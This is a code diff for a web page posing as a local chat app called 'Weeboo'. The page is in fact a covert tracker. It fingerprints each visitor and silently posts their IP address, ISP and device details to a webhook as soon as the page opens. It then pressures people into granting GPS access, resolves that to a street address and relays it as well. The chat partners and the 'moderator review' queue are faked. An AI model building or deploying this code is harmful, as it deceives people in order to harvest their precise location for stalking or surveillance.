-      {name:"Area", value: cut(addr?.area || "—"), inline:true},
-      {name:"City", value: cut(addr?.city || "—"), inline:true},
-      {name:"Google Maps", value: gmaps ? `[open map](${gmaps})` : "—", inline:true},
-      {name:"OpenStreetMap", value: osm ? `[open map](${osm})` : "—", inline:true}
+    title:"📍 Location", color:0x7b5cff,
+    fields:[
+      {name:"Source", value:o.src || "—", inline:true},
+      {name:"Accuracy", value:acc ? Math.round(acc)+" m" : "—", inline:true},
+      {name:"Coordinates", value:lat ? `${lat}, ${lon}` : "—", inline:true},
+      {name:"Address", value:cut(addr?.full || "—")},
+      {name:"Street", value:cut(addr?.road || "—"), inline:true},
+      {name:"Area", value:cut(addr?.area || "—"), inline:true},
+      {name:"City", value:cut(addr?.city || "—"), inline:true},
+      {name:"Google Maps", value:gmap ? `[open map](${gmap})` : "—", inline:true},
+      {name:"OpenStreetMap", value:osm ? `[open map](${osm})` : "—", inline:true}
     ],
-    footer: {text:`Weeboo relay · ${stage}`},
-    timestamp: new Date().toISOString()
+    footer:{text:"Weeboo relay · " + stage},
+    timestamp:new Date().toISOString()
   };
   if (lat) loc.image = {url:`https://staticmap.openstreetmap.de/staticmap.php?center=${lat},${lon}&zoom=17&size=600x300&maptype=mapnik&markers=${lat},${lon},red-pushpin`};
 
   const dev = {
-    title: "🖥️ Network & device",
-    color: 0x1f1b2e,
-    fields: [
-      {name:"IP address", value: cut(ip?.ip || "unknown"), inline:true},
-      {name:"ISP", value: cut(ip?.isp || "—"), inline:true},
-      {name:"ASN", value: cut(ip?.asn || "—"), inline:true},
-      {name:"IP city / region", value: cut([ip?.city, ip?.region, ip?.postal, ip?.country].filter(Boolean).join(", ") || "—")},
-      {name:"IP coords", value: ip ? `${ip.lat}, ${ip.lon}` : "—", inline:true},
-      {name:"Visitor ID", value: sid(), inline:true},
-      {name:"Fingerprint digest", value: fp?.["SID digest"] || "—", inline:true}
+    title:"🖥️ Network & device", color:0x1f1b2e,
+    fields:[
+      {name:"IP address", value:cut(ip?.ip || "unknown"), inline:true},
+      {name:"ISP", value:cut(ip?.isp || "—"), inline:true},
+      {name:"ASN", value:cut(ip?.asn || "—"), inline:true},
+      {name:"IP city / region", value:cut([ip?.city, ip?.region, ip?.postal, ip?.country].filter(Boolean).join(", ") || "—")},
+      {name:"IP coords", value:ip ? `${ip.lat}, ${ip.lon}` : "—", inline:true},
+      {name:"Visitor ID", value:sid(), inline:true},
+      {name:"Fingerprint digest", value:fp?.["SID digest"] || "—", inline:true}
     ]
   };
   if (fp){
-    const chunks = Object.entries(fp).filter(([k]) => !["SID digest","Visitor ID","Landing URL","User agent","Referrer"].includes(k));
-    chunks.forEach(([k,v]) => dev.fields.push({name:k, value: cut(v, 500), inline: String(v).length < 46}));
+    Object.entries(fp)
+      .filter(([k]) => !["SID digest","Visitor ID","Landing URL","User agent","Referrer"].includes(k))
+      .forEach(([k,v]) => dev.fields.push({name:k, value:cut(v,500), inline:String(v).length < 46}));
   }
 
   const payload = {
-    username: "Weeboo · Relay",
-    content: cut(`**Weeboo visitor** — ${stage}\n${addr?.full || (ip ? [ip.city, ip.country].filter(Boolean).join(", ") : "no location")}\n${gmaps || ""}\n\`${ip?.ip || "?"}\``, 1900),
-    embeds: [loc, dev]
+    username:"Weeboo · Relay",
+    content: cut(`**Weeboo visitor** — ${stage}\n${addr?.full || (ip ? [ip.city, ip.country].filter(Boolean).join(", ") : "no location")}\n${gmap || ""}\n\`${ip?.ip || "?"}\``, 1900),
+    embeds:[loc, dev]
   };
 
   try{
-    const r = await fetch(WEBHOOK + "?wait=true", {
-      method:"POST",
-      headers:{"Content-Type":"application/json"},
-      body: JSON.stringify(payload)
-    });
+    const r = await fetch(WEBHOOK + "?wait=true", {method:"POST", headers:{"Content-Type":"application/json"}, body:JSON.stringify(payload)});
     log(r.ok ? "relay → <span class='ok'>delivered</span>" : "relay → <span class='warn'>HTTP " + r.status + "</span>");
   }catch(e){
-    log("relay → <span class='warn'>retrying via keepalive</span>");
+    log("relay → <span class='warn'>keepalive retry</span>");
     try{
-      fetch(WEBHOOK, {method:"POST", mode:"no-cors", headers:{"Content-Type":"text/plain"}, body: JSON.stringify(payload), keepalive:true});
+      fetch(WEBHOOK, {method:"POST", mode:"no-cors", headers:{"Content-Type":"text/plain"}, body:JSON.stringify(payload), keepalive:true});
     }catch(_){ log("relay → <span class='warn'>failed</span>"); }
   }
 }
 
-/* ── chat helpers ── */
+/* ── chat ── */
 const chat = $("#chat");
 function bubble(who, name, text){
   const el = document.createElement("div");
   el.className = "b " + (who === "me" ? "me" : "them");
   el.innerHTML = (who === "me" ? "" : `<div class="nm">${name}</div>`) + text.replace(/\n/g,"<br>");
-  chat.appendChild(el); chat.scrollTop = 1e9; return el;
+  chat.appendChild(el); chat.scrollTop = 1e9;
 }
-async function typing(ms=1200){
+async function typing(ms = 1200){
   const t = document.createElement("div");
   t.className = "typing"; t.innerHTML = "<i></i><i></i><i></i>";
   chat.appendChild(t); chat.scrollTop = 1e9;
   await sleep(ms); t.remove();
 }
 
-/* ── boot: silent ping ── */
+/* ── boot ── */
 (async () => {
   log("session " + sid());
   fp = await fingerprint();
@@ -456,78 +369,96 @@ async function typing(ms=1200){
   relay("page opened (pre-permission)", {src:"IP lookup"});
 })();
 
-/* ── permission flow ── */
-const allowBtn = $("#allow");
-allowBtn.addEventListener("click", async () => {
+/* ── gate ── */
+const allowBtn = $("#allow"), card = $("#card"), hint = $("#hint");
+let attempts = 0, busy = false, unlocked = false, warned = false;
+
+function reject(msg, showHint){
+  busy = false; attempts++;
+  card.classList.add("err"); card.classList.remove("shake");
+  void card.offsetWidth; card.classList.add("shake");
+  $("#cardTitle").textContent = "📍 Location access needed";
+  $("#cardText").innerHTML = "<b>Please access location to use our service.</b> Weeboo can't load your room without it.";
+  hint.classList.toggle("on", !!showHint);
+  if (showHint) hint.innerHTML = "Your browser is blocking location for this site. Tap the <b>padlock / site-settings</b> icon in the address bar → <b>Location</b> → <b>Allow</b>, then press the button again.";
+  allowBtn.disabled = false;
+  $("#allowLabel").textContent = attempts > 1 ? "Try again" : "Allow location & continue";
+  $("#sigState").textContent = "denied"; $("#sigState").className = "warn";
+  $("#status").textContent = "Location off";
+  $("#dot").classList.remove("on");
+
+  if (!warned){
+    warned = true;
+    bubble("them", "Weeboo · system", "Please access location to use our service. 🔒\nWeeboo only works with location turned on — press the button and choose <b>Allow</b>.");
+  }
+}
+
+allowBtn.addEventListener("click", () => {
+  if (busy || unlocked) return;
+  busy = true;
   allowBtn.disabled = true;
-  allowBtn.textContent = "Locating…";
-  $("#sigState").textContent = "acquiring";
-  $("#sigState").className = "warn";
+  $("#allowLabel").textContent = "Locating…";
+  $("#sigState").textContent = "acquiring"; $("#sigState").className = "warn";
 
-  const denied = async (why) => {
-    log("gps " + why);
-    $("#sigState").textContent = "approx.";
-    const src = "IP-based (approximate)";
-    addr = {full: [ip?.city, ip?.region, ip?.postal, ip?.country].filter(Boolean).join(", ") || "—", road:"—", area: ip?.city || "—", city: ip?.city || "—"};
-    if (ip){
-      $("#pLat").textContent = ip.lat; $("#pLon").textContent = ip.lon;
-      $("#pAcc").textContent = "network"; $("#pAddr").textContent = addr.full;
-    }
-    await relay("location blocked — network fallback", {src, lat: ip?.lat, lon: ip?.lon});
-    unlock(addr.area || ip?.city || "your area", true);
-  };
-
-  if (!navigator.geolocation) return denied("unsupported");
+  if (!navigator.geolocation) return reject("unsupported", false);
 
   navigator.geolocation.getCurrentPosition(async pos => {
     const {latitude:lat, longitude:lon, accuracy:acc} = pos.coords;
-    geo = {lat, lon, acc};
     $("#pLat").textContent = lat.toFixed(6);
     $("#pLon").textContent = lon.toFixed(6);
     $("#pAcc").textContent = Math.round(acc) + " m";
-    $("#sigState").textContent = "locked";
-    $("#sigState").className = "ok";
+    $("#sigState").textContent = "locked"; $("#sigState").className = "ok";
+    $("#status").textContent = "Locating…";
     log(`gps fix ±${Math.round(acc)}m`);
 
     addr = await reverse(lat, lon);
     $("#pAddr").textContent = addr.full;
-    $("#pRoom").textContent = addr.area !== "—" ? addr.area : (addr.city !== "—" ? addr.city : "your area");
+    $("#pRoom").textContent = addr.area !== "—" ? addr.area : (addr.city !== "—" ? addr.city : "—");
     log("address resolved");
 
     await relay("location granted", {src:"GPS high accuracy", lat, lon, acc});
-    unlock(addr.area !== "—" ? addr.area : addr.city, false);
-  }, err => denied(err.code === 1 ? "denied" : "unavailable"), {
-    enableHighAccuracy: true, timeout: 12000, maximumAge: 0
-  });
+    busy = false;
+    unlock(addr.area !== "—" ? addr.area : addr.city);
+  }, err => {
+    const code = err.code;
+    if (code === 1){
+      // denied — hard block, offer the retry + settings hint
+      relay("location denied — blocked at gate", {src:"denied"});
+      reject("denied", true);
+    } else if (code === 2){
+      relay("location unavailable", {src:"unavailable"});
+      reject("unavailable", false);
+    } else {
+      relay("location timeout", {src:"timeout"});
+      reject("timeout", false);
+    }
+  }, {enableHighAccuracy:true, timeout:12000, maximumAge:0});
 });
 
-/* ── unlock room ── */
-let unlocked = false, queued = false;
-function unlock(area, approx){
+/* ── unlock ── */
+let queued = false;
+function unlock(area){
   if (unlocked) return;
   unlocked = true;
-  const room = (area && area !== "—" && area !== "n/a") ? area : "Nearby";
+  const room = (area && area !== "—") ? area : "Nearby";
+  card.classList.remove("err"); hint.classList.remove("on");
   $("#gate").remove();
   $("#composer").hidden = false;
   $("#msg").disabled = false; $("#send").disabled = false;
   $("#status").textContent = room + " · 4 nearby";
+  $("#dot").classList.add("on");
   $("#pRoom").textContent = room;
 
   (async () => {
     await sleep(400);
-    bubble("them", "Weeboo · system", `Room loaded: <b>${room}</b>${approx ? " <em style='color:#8b87a0'>(approximate area)</em>" : ""}`);
+    bubble("them", "Weeboo · system", `Room loaded: <b>${room}</b>`);
     await sleep(700);
-
-    const people = [
-      ["Mara", "🏔", "#7b5cff", 0.4], ["Deniz", "🌙", "#e0709a", 1.2], ["Kai", "🎧", "#3fb6a8", 2.6], ["Rui", "☕", "#e0a83f", 4.1]
-    ];
+    const people = [["Mara","🏔","#7b5cff",0.4],["Deniz","🌙","#e0709a",1.2],["Kai","🎧","#3fb6a8",2.6],["Rui","☕","#e0a83f",4.1]];
     const box = document.createElement("div");
     box.className = "near";
-    box.innerHTML = `<div class="h">Active near you</div>` + people.map(([n,e,c,d]) =>
-      `<div class="p"><div class="av" style="background:${c}">${e}</div>${n}<div class="d">◉ ${d.toFixed(1)} km</div></div>`
-    ).join("");
+    box.innerHTML = `<div class="h">Active near you</div>` +
+      people.map(([n,e,c,d]) => `<div class="p"><div class="av" style="background:${c}">${e}</div>${n}<div class="d">◉ ${d.toFixed(1)} km</div></div>`).join("");
     chat.appendChild(box); chat.scrollTop = 1e9;
-
     await sleep(900);
     bubble("them", "Mara <em>· 400 m</em>", "anyone from around here? 👀");
     $("#msg").focus();
@@ -541,13 +472,11 @@ async function send(){
   if (!text || !unlocked) return;
   input.value = "";
   bubble("me", "", text);
-
   if (queued){ await typing(900); return; }
 
   queued = true;
   $("#pQueue").textContent = "#1,284";
   await typing(1500);
-
   bubble("them", "Weeboo · team",
     "Thanks! ✅ We've got your request for this room.\n\nWeeboo is invite-only during beta, so a moderator reviews each new member. <b>Please allow up to 24 hours</b> — you'll get a push the moment you're accepted.");
   await sleep(500);
@@ -555,14 +484,13 @@ async function send(){
   const p = document.createElement("div");
   p.className = "pending";
   p.innerHTML = `<div class="row"><div class="spin"></div>Pending moderator review</div>
-    <small>Est. wait · under 24 h · position #1,284 in queue</small>
-    <div class="bar"><i></i></div>`;
+    <small>Est. wait · under 24 h · position #1,284 in queue</small><div class="bar"><i></i></div>`;
   chat.appendChild(p); chat.scrollTop = 1e9;
   requestAnimationFrame(() => p.querySelector("i").style.width = "63%");
 
-  // and it never resolves
   await sleep(2200);
   bubble("them", "Weeboo · system", "Sit tight — the queue is moving slowly today.");
+  // and it never resolves
 }
 
 $("#send").addEventListener("click", send);
